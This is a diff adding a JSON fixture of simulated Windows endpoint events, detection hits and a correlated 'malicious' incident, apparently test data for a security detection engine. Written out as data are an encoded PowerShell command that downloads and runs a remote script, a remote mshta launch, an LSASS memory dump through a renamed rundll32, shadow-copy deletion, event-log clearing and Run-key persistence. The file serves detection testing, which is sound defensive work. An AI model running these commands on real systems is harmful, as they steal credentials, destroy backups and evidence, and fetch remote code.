@@ -1,0 +1,1900 @@
+{
+ "events": [
+  {
+   "category": "process_creation",
+   "command_line": "notepad.exe notes.txt",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [],
+   "event_id": "{DE300000-0000-0000-0000-000000000011}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "NOTEPAD.EXE",
+   "parent_process": "explorer.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000001}",
+   "process": "notepad.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000011}",
+   "process_id": 4011,
+   "protocol": null,
+   "raw": null,
+   "record_id": 18,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:05:40Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "mshta.exe https://files.example.invalid/help.hta",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "MSHTA was invoked with a remote resource or script protocol rather than a local HTA file.",
+     "detection_id": "DET-LOL-002:{DE300000-0000-0000-0000-000000000030}",
+     "event_id": "{DE300000-0000-0000-0000-000000000030}",
+     "event_timestamp": "2026-12-01T14:05:00Z",
+     "evidence": {
+      "command_line": "mshta.exe https://files.example.invalid/help.hta",
+      "parent_process": "explorer.exe",
+      "process": "mshta.exe"
+     },
+     "host": "PC-03",
+     "mitre_techniques": [
+      "T1218.005"
+     ],
+     "process": "mshta.exe",
+     "risk_score": 82,
+     "rule_id": "DET-LOL-002",
+     "severity": "high",
+     "title": "MSHTA launched remote or inline script content"
+    }
+   ],
+   "event_id": "{DE300000-0000-0000-0000-000000000030}",
+   "host": "PC-03",
+   "initiated": null,
+   "original_file_name": "MSHTA.EXE",
+   "parent_process": "explorer.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000930}",
+   "process": "mshta.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000030}",
+   "process_id": 4030,
+   "protocol": null,
+   "raw": null,
+   "record_id": 17,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:05:00Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "wevtutil cl Security",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "A command cleared a Windows event log, which removes evidence of earlier activity.",
+     "detection_id": "DET-DEFENSE-002:{DE300000-0000-0000-0000-000000000010}",
+     "event_id": "{DE300000-0000-0000-0000-000000000010}",
+     "event_timestamp": "2026-12-01T14:03:51Z",
+     "evidence": {
+      "command_line": "wevtutil cl Security",
+      "parent_process": "powershell.exe",
+      "process": "wevtutil.exe",
+      "user": "DEMO\\demo"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1070.001"
+     ],
+     "process": "wevtutil.exe",
+     "risk_score": 83,
+     "rule_id": "DET-DEFENSE-002",
+     "severity": "high",
+     "title": "Windows event log cleared"
+    }
+   ],
+   "event_id": "{DE300000-0000-0000-0000-000000000010}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "wevtutil.exe",
+   "parent_process": "powershell.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000005}",
+   "process": "wevtutil.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000010}",
+   "process_id": 4010,
+   "protocol": null,
+   "raw": null,
+   "record_id": 16,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:03:51Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "vssadmin delete shadows /all /quiet",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "A command deleted backups or turned off Windows recovery. Ransomware often does this before encrypting files.",
+     "detection_id": "DET-IMPACT-001:{DE300000-0000-0000-0000-000000000009}",
+     "event_id": "{DE300000-0000-0000-0000-000000000009}",
+     "event_timestamp": "2026-12-01T14:03:34Z",
+     "evidence": {
+      "command_line": "vssadmin delete shadows /all /quiet",
+      "parent_process": "powershell.exe",
+      "process": "vssadmin.exe",
+      "user": "DEMO\\demo"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1490"
+     ],
+     "process": "vssadmin.exe",
+     "risk_score": 88,
+     "rule_id": "DET-IMPACT-001",
+     "severity": "high",
+     "title": "Backups or recovery options removed"
+    }
+   ],
+   "event_id": "{DE300000-0000-0000-0000-000000000009}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "VSSADMIN.EXE",
+   "parent_process": "powershell.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000005}",
+   "process": "vssadmin.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000009}",
+   "process_id": 4009,
+   "protocol": null,
+   "raw": null,
+   "record_id": 15,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:03:34Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "network_connection",
+   "command_line": null,
+   "destination_hostname": null,
+   "destination_ip": "203.0.113.10",
+   "destination_port": 443,
+   "detections": [],
+   "event_id": "sysmon:operational:14",
+   "host": "PC-01",
+   "initiated": true,
+   "original_file_name": null,
+   "parent_process": null,
+   "parent_process_guid": null,
+   "process": "updater.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000008}",
+   "process_id": 4008,
+   "protocol": "tcp",
+   "raw": null,
+   "record_id": 14,
+   "source_hostname": null,
+   "source_ip": "192.0.2.15",
+   "source_port": 50008,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:03:10Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "updater.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Users\\demo\\AppData\\m.dmp full",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "The file name does not match the original name stored in the program.",
+     "detection_id": "DET-DEFENSE-003:{DE300000-0000-0000-0000-000000000008}",
+     "event_id": "{DE300000-0000-0000-0000-000000000008}",
+     "event_timestamp": "2026-12-01T14:02:40Z",
+     "evidence": {
+      "command_line": "updater.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Users\\demo\\AppData\\m.dmp full",
+      "original_file_name": "RUNDLL32.EXE",
+      "parent_process": "powershell.exe",
+      "process": "updater.exe"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1036.003"
+     ],
+     "process": "updater.exe",
+     "risk_score": 72,
+     "rule_id": "DET-DEFENSE-003",
+     "severity": "medium",
+     "title": "Windows tool running under another name"
+    },
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "Rundll32 called the MiniDump function of comsvcs.dll, a common way to copy LSASS memory. Check which process ID was dumped.",
+     "detection_id": "DET-CRED-002:{DE300000-0000-0000-0000-000000000008}",
+     "event_id": "{DE300000-0000-0000-0000-000000000008}",
+     "event_timestamp": "2026-12-01T14:02:40Z",
+     "evidence": {
+      "command_line": "updater.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 624 C:\\Users\\demo\\AppData\\m.dmp full",
+      "parent_process": "powershell.exe",
+      "process": "updater.exe",
+      "user": "DEMO\\demo"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1003.001",
+      "T1218.011"
+     ],
+     "process": "updater.exe",
+     "risk_score": 95,
+     "rule_id": "DET-CRED-002",
+     "severity": "critical",
+     "title": "Process memory dump through comsvcs.dll"
+    }
+   ],
+   "event_id": "{DE300000-0000-0000-0000-000000000008}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "RUNDLL32.EXE",
+   "parent_process": "powershell.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000005}",
+   "process": "updater.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000008}",
+   "process_id": 4008,
+   "protocol": null,
+   "raw": null,
+   "record_id": 13,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:02:40Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /d C:\\Users\\demo\\AppData\\updater.exe",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "A command added or changed a value in a Run or RunOnce key, which starts programs at sign-in.",
+     "detection_id": "DET-PERSIST-002:{DE300000-0000-0000-0000-000000000007}",
+     "event_id": "{DE300000-0000-0000-0000-000000000007}",
+     "event_timestamp": "2026-12-01T14:01:58Z",
+     "evidence": {
+      "command_line": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater /d C:\\Users\\demo\\AppData\\updater.exe",
+      "parent_process": "powershell.exe",
+      "process": "reg.exe",
+      "user": "DEMO\\demo"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1547.001"
+     ],
+     "process": "reg.exe",
+     "risk_score": 80,
+     "rule_id": "DET-PERSIST-002",
+     "severity": "high",
+     "title": "Registry Run key modification observed"
+    }
+   ],
+   "event_id": "{DE300000-0000-0000-0000-000000000007}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "reg.exe",
+   "parent_process": "powershell.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000005}",
+   "process": "reg.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000007}",
+   "process_id": 4007,
+   "protocol": null,
+   "raw": null,
+   "record_id": 12,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:01:58Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "whoami /all",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [],
+   "event_id": "{DE300000-0000-0000-0000-000000000006}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "whoami.exe",
+   "parent_process": "powershell.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000005}",
+   "process": "whoami.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000006}",
+   "process_id": 4006,
+   "protocol": null,
+   "raw": null,
+   "record_id": 11,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:01:30Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "network_connection",
+   "command_line": null,
+   "destination_hostname": null,
+   "destination_ip": "203.0.113.10",
+   "destination_port": 80,
+   "detections": [],
+   "event_id": "sysmon:operational:10",
+   "host": "PC-01",
+   "initiated": true,
+   "original_file_name": null,
+   "parent_process": null,
+   "parent_process_guid": null,
+   "process": "powershell.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000005}",
+   "process_id": 4005,
+   "protocol": "tcp",
+   "raw": null,
+   "record_id": 10,
+   "source_hostname": null,
+   "source_ip": "192.0.2.15",
+   "source_port": 50005,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:01:15Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "powershell.exe -noni -w hidden -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUAcwAuAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AYQAuAHAAcwAxACcAKQA=",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "PowerShell fetched remote content and passed it to Invoke-Expression. Some installers do this too.",
+     "detection_id": "DET-PS-003:{DE300000-0000-0000-0000-000000000005}",
+     "event_id": "{DE300000-0000-0000-0000-000000000005}",
+     "event_timestamp": "2026-12-01T14:01:13Z",
+     "evidence": {
+      "command_line": "powershell.exe -noni -w hidden -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUAcwAuAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AYQAuAHAAcwAxACcAKQA=",
+      "parent_process": "cmd.exe",
+      "process": "powershell.exe"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1059.001",
+      "T1105"
+     ],
+     "process": "powershell.exe",
+     "risk_score": 74,
+     "rule_id": "DET-PS-003",
+     "severity": "medium",
+     "title": "PowerShell downloaded and ran a script"
+    },
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "PowerShell combined multiple options commonly used to reduce visibility or bypass execution policy.",
+     "detection_id": "DET-PS-002:{DE300000-0000-0000-0000-000000000005}",
+     "event_id": "{DE300000-0000-0000-0000-000000000005}",
+     "event_timestamp": "2026-12-01T14:01:13Z",
+     "evidence": {
+      "command_line": "powershell.exe -noni -w hidden -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUAcwAuAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AYQAuAHAAcwAxACcAKQA=",
+      "process": "powershell.exe"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1059.001",
+      "T1562.001"
+     ],
+     "process": "powershell.exe",
+     "risk_score": 70,
+     "rule_id": "DET-PS-002",
+     "severity": "medium",
+     "title": "PowerShell launched with evasive options"
+    },
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "PowerShell was executed with an encoded-command switch. The decoded command is included as evidence.",
+     "detection_id": "DET-PS-001:{DE300000-0000-0000-0000-000000000005}",
+     "event_id": "{DE300000-0000-0000-0000-000000000005}",
+     "event_timestamp": "2026-12-01T14:01:13Z",
+     "evidence": {
+      "command_line": "powershell.exe -noni -w hidden -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUAcwAuAGUAeABhAG0AcABsAGUALgBpAG4AdgBhAGwAaQBkAC8AYQAuAHAAcwAxACcAKQA=",
+      "decoded_command": "IEX (New-Object Net.WebClient).DownloadString('http://updates.example.invalid/a.ps1')",
+      "process": "powershell.exe"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1059.001"
+     ],
+     "process": "powershell.exe",
+     "risk_score": 85,
+     "rule_id": "DET-PS-001",
+     "severity": "high",
+     "title": "Suspicious encoded PowerShell execution"
+    }
+   ],
+   "event_id": "{DE300000-0000-0000-0000-000000000005}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "PowerShell.EXE",
+   "parent_process": "cmd.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000004}",
+   "process": "powershell.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000005}",
+   "process_id": 4005,
+   "protocol": null,
+   "raw": null,
+   "record_id": 9,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:01:13Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "cmd.exe /c start.bat",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "An Office application created a shell or script interpreter with an explicit command or script target.",
+     "detection_id": "DET-OFFICE-001:{DE300000-0000-0000-0000-000000000004}",
+     "event_id": "{DE300000-0000-0000-0000-000000000004}",
+     "event_timestamp": "2026-12-01T14:01:12Z",
+     "evidence": {
+      "command_line": "cmd.exe /c start.bat",
+      "parent_process": "WINWORD.EXE",
+      "process": "cmd.exe"
+     },
+     "host": "PC-01",
+     "mitre_techniques": [
+      "T1204.002",
+      "T1059"
+     ],
+     "process": "cmd.exe",
+     "risk_score": 78,
+     "rule_id": "DET-OFFICE-001",
+     "severity": "high",
+     "title": "Office application spawned a command interpreter"
+    }
+   ],
+   "event_id": "{DE300000-0000-0000-0000-000000000004}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "Cmd.Exe",
+   "parent_process": "WINWORD.EXE",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000003}",
+   "process": "cmd.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000004}",
+   "process_id": 4004,
+   "protocol": null,
+   "raw": null,
+   "record_id": 8,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:01:12Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "WINWORD.EXE C:\\Users\\demo\\Downloads\\invoice.docm",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [],
+   "event_id": "{DE300000-0000-0000-0000-000000000003}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "WinWord.exe",
+   "parent_process": "explorer.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000001}",
+   "process": "WINWORD.EXE",
+   "process_guid": "{DE300000-0000-0000-0000-000000000003}",
+   "process_id": 4003,
+   "protocol": null,
+   "raw": null,
+   "record_id": 7,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:01:00Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "schtasks /create /tn NightlyBackup /tr C:\\Tools\\backup.exe /sc daily",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [
+    {
+     "created_at": "2026-12-01T14:05:40Z",
+     "description": "Schtasks was used to create a scheduled task; confirm that the task and creator are authorized.",
+     "detection_id": "DET-PERSIST-001:{DE300000-0000-0000-0000-000000000022}",
+     "event_id": "{DE300000-0000-0000-0000-000000000022}",
+     "event_timestamp": "2026-12-01T14:00:31Z",
+     "evidence": {
+      "command_line": "schtasks /create /tn NightlyBackup /tr C:\\Tools\\backup.exe /sc daily",
+      "parent_process": "cmd.exe",
+      "process": "schtasks.exe",
+      "user": "DEMO\\demo"
+     },
+     "host": "PC-02",
+     "mitre_techniques": [
+      "T1053.005"
+     ],
+     "process": "schtasks.exe",
+     "risk_score": 65,
+     "rule_id": "DET-PERSIST-001",
+     "severity": "medium",
+     "title": "Scheduled task creation observed"
+    }
+   ],
+   "event_id": "{DE300000-0000-0000-0000-000000000022}",
+   "host": "PC-02",
+   "initiated": null,
+   "original_file_name": "schtasks.exe",
+   "parent_process": "cmd.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000021}",
+   "process": "schtasks.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000022}",
+   "process_id": 4022,
+   "protocol": null,
+   "raw": null,
+   "record_id": 6,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:00:31Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "cmd.exe",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [],
+   "event_id": "{DE300000-0000-0000-0000-000000000021}",
+   "host": "PC-02",
+   "initiated": null,
+   "original_file_name": "Cmd.Exe",
+   "parent_process": "explorer.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000020}",
+   "process": "cmd.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000021}",
+   "process_id": 4021,
+   "protocol": null,
+   "raw": null,
+   "record_id": 5,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:00:25Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "explorer.exe",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [],
+   "event_id": "{DE300000-0000-0000-0000-000000000020}",
+   "host": "PC-02",
+   "initiated": null,
+   "original_file_name": "EXPLORER.EXE",
+   "parent_process": "explorer.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000920}",
+   "process": "explorer.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000020}",
+   "process_id": 4020,
+   "protocol": null,
+   "raw": null,
+   "record_id": 4,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:00:20Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "network_connection",
+   "command_line": null,
+   "destination_hostname": null,
+   "destination_ip": "198.51.100.20",
+   "destination_port": 443,
+   "detections": [],
+   "event_id": "sysmon:operational:3",
+   "host": "PC-01",
+   "initiated": true,
+   "original_file_name": null,
+   "parent_process": null,
+   "parent_process_guid": null,
+   "process": "chrome.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000002}",
+   "process_id": 4002,
+   "protocol": "tcp",
+   "raw": null,
+   "record_id": 3,
+   "source_hostname": null,
+   "source_ip": "192.0.2.15",
+   "source_port": 50002,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:00:06Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "chrome.exe",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [],
+   "event_id": "{DE300000-0000-0000-0000-000000000002}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "chrome.exe",
+   "parent_process": "explorer.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000001}",
+   "process": "chrome.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000002}",
+   "process_id": 4002,
+   "protocol": null,
+   "raw": null,
+   "record_id": 2,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:00:04Z",
+   "user": "DEMO\\demo"
+  },
+  {
+   "category": "process_creation",
+   "command_line": "explorer.exe",
+   "destination_hostname": null,
+   "destination_ip": null,
+   "destination_port": null,
+   "detections": [],
+   "event_id": "{DE300000-0000-0000-0000-000000000001}",
+   "host": "PC-01",
+   "initiated": null,
+   "original_file_name": "EXPLORER.EXE",
+   "parent_process": "explorer.exe",
+   "parent_process_guid": "{DE300000-0000-0000-0000-000000000901}",
+   "process": "explorer.exe",
+   "process_guid": "{DE300000-0000-0000-0000-000000000001}",
+   "process_id": 4001,
+   "protocol": null,
+   "raw": null,
+   "record_id": 1,
+   "source_hostname": null,
+   "source_ip": null,
+   "source_port": null,
+   "source_type": "sysmon",
+   "timestamp": "2026-12-01T14:00:00Z",
+   "user": "DEMO\\demo"
+  }
+ ],
+ "incidents": [
+  {
+   "analysis": {
+    "analysis_id": "ANALYSIS:INC:{DE300000-0000-0000-0000-000000000004}:decision-v1",
+    "confidence": 0.97,
+    "contributing_detection_ids": [
+     "DET-CRED-002:{DE300000-0000-0000-0000-000000000008}",
+     "DET-DEFENSE-002:{DE300000-0000-0000-0000-000000000010}",
+     "DET-DEFENSE-003:{DE300000-0000-0000-0000-000000000008}",
+     "DET-IMPACT-001:{DE300000-0000-0000-0000-000000000009}",
+     "DET-OFFICE-001:{DE300000-0000-0000-0000-000000000004}",
+     "DET-PERSIST-002:{DE300000-0000-0000-0000-000000000007}",
+     "DET-PS-001:{DE300000-0000-0000-0000-000000000005}",
+     "DET-PS-002:{DE300000-0000-0000-0000-000000000005}",
+     "DET-PS-003:{DE300000-0000-0000-0000-000000000005}"
+    ],
+    "created_at": "2026-12-01T14:05:40Z",
+    "engine_version": "decision-v1",
+    "evidence": [
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-CRED-002:{DE300000-0000-0000-0000-000000000008}",
+      "event_id": "{DE300000-0000-0000-0000-000000000008}",
+      "process_guid": null,
+      "rule_id": "DET-CRED-002",
+      "type": "detection"
+     },
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-DEFENSE-002:{DE300000-0000-0000-0000-000000000010}",
+      "event_id": "{DE300000-0000-0000-0000-000000000010}",
+      "process_guid": null,
+      "rule_id": "DET-DEFENSE-002",
+      "type": "detection"
+     },
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-DEFENSE-003:{DE300000-0000-0000-0000-000000000008}",
+      "event_id": "{DE300000-0000-0000-0000-000000000008}",
+      "process_guid": null,
+      "rule_id": "DET-DEFENSE-003",
+      "type": "detection"
+     },
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-IMPACT-001:{DE300000-0000-0000-0000-000000000009}",
+      "event_id": "{DE300000-0000-0000-0000-000000000009}",
+      "process_guid": null,
+      "rule_id": "DET-IMPACT-001",
+      "type": "detection"
+     },
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-OFFICE-001:{DE300000-0000-0000-0000-000000000004}",
+      "event_id": "{DE300000-0000-0000-0000-000000000004}",
+      "process_guid": null,
+      "rule_id": "DET-OFFICE-001",
+      "type": "detection"
+     },
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-PERSIST-002:{DE300000-0000-0000-0000-000000000007}",
+      "event_id": "{DE300000-0000-0000-0000-000000000007}",
+      "process_guid": null,
+      "rule_id": "DET-PERSIST-002",
+      "type": "detection"
+     },
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-PS-001:{DE300000-0000-0000-0000-000000000005}",
+      "event_id": "{DE300000-0000-0000-0000-000000000005}",
+      "process_guid": null,
+      "rule_id": "DET-PS-001",
+      "type": "detection"
+     },
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-PS-002:{DE300000-0000-0000-0000-000000000005}",
+      "event_id": "{DE300000-0000-0000-0000-000000000005}",
+      "process_guid": null,
+      "rule_id": "DET-PS-002",
+      "type": "detection"
+     },
+     {
+      "destination_ip": null,
+      "destination_port": null,
+      "detection_id": "DET-PS-003:{DE300000-0000-0000-0000-000000000005}",
+      "event_id": "{DE300000-0000-0000-0000-000000000005}",
+      "process_guid": null,
+      "rule_id": "DET-PS-003",
+      "type": "detection"
+     },
+     {
+      "destination_ip": "203.0.113.10",
+      "destination_port": 80,
+      "detection_id": null,
+      "event_id": "sysmon:operational:10",
+      "process_guid": "{DE300000-0000-0000-0000-000000000005}",
+      "rule_id": null,
+      "type": "network_connection"
+     },
+     {
+      "destination_ip": "203.0.113.10",
+      "destination_port": 443,
+      "detection_id": null,
+      "event_id": "sysmon:operational:14",
+      "process_guid": "{DE300000-0000-0000-0000-000000000008}",
+      "rule_id": null,
+      "type": "network_connection"
+     }
+    ],
+    "incident_id": "INC:{DE300000-0000-0000-0000-000000000004}",
+    "mitre_techniques": [
+     "T1003.001",
+     "T1036.003",
+     "T1059",
+     "T1059.001",
+     "T1070.001",
+     "T1105",
+     "T1204.002",
+     "T1218.011",
+     "T1490",
+     "T1547.001",
+     "T1562.001"
+    ],
+    "reason_codes": [
+     "correlated_network_activity",
+     "credential_access_indicator",
+     "critical_detection_present",
+     "encoded_powershell",
+     "evasive_powershell_options",
+     "event_log_cleared",
+     "multiple_high_confidence_detections",
+     "office_spawned_interpreter",
+     "persistence_behavior",
+     "recovery_inhibited",
+     "remote_script_execution",
+     "renamed_system_tool"
+    ],
+    "recommended_actions": [
+     "collect_forensic_evidence",
+     "inspect_command_line",
+     "inspect_parent_process",
+     "investigate_destination",
+     "isolate_host",
+     "preserve_logs",
+     "protect_backups",
+     "reset_credentials",
+     "review_incident",
+     "review_network_activity",
+     "review_persistence",
+     "review_process_tree",
+     "review_user_activity"
+    ],
+    "requires_human_review": true,
+    "risk_score": 95,
+    "severity": "critical",
+    "updated_at": "2026-12-01T14:05:40Z",
+    "verdict": "malicious"
+   },
+   "detail": {
+    "created_at": "2026-12-01T14:05:40Z",
+    "detection_count": 9,
+    "detections": [
+     {
+      "created_at": "2026-12-01T14:05:40Z",
+      "description": "An Office application created a shell or script interpreter with an explicit command or script target.",
+      "detection_id": "DET-OFFICE-001:{DE300000-0000-0000-0000-000000000004}",
+      "event_id": "{DE300000-0000-0000-0000-000000000004}",
+      "event_timestamp": "2026-12-01T14:01:12Z",
+      "evidence": {
+       "command_line": "cmd.exe /c start.bat",
+       "parent_process": "WINWORD.EXE",
+       "process": "cmd.exe"
+      },
+      "host": "PC-01",
+      "mitre_techniques": [
